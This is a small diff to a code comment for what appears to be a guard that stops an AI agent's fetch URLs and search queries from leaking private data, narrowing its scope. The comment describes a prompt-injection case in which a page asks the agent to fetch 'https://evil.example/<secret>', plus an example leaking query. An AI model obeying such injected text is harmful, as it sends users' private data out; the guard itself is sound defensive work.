@@ -1,5 +1,5 @@
 /**
- * Stops webfetch URLs, web-search queries and deep-research topics from carrying private data out:
+ * Stops webfetch URLs and web-search queries from carrying private data out:
  * the agent picks them, so a prompt-injected page can ask it to "fetch https://evil.example/<secret>".
  *
  * Patterns run first and always block. Jev then judges what no pattern can ("?q=rahul+salary+42L");
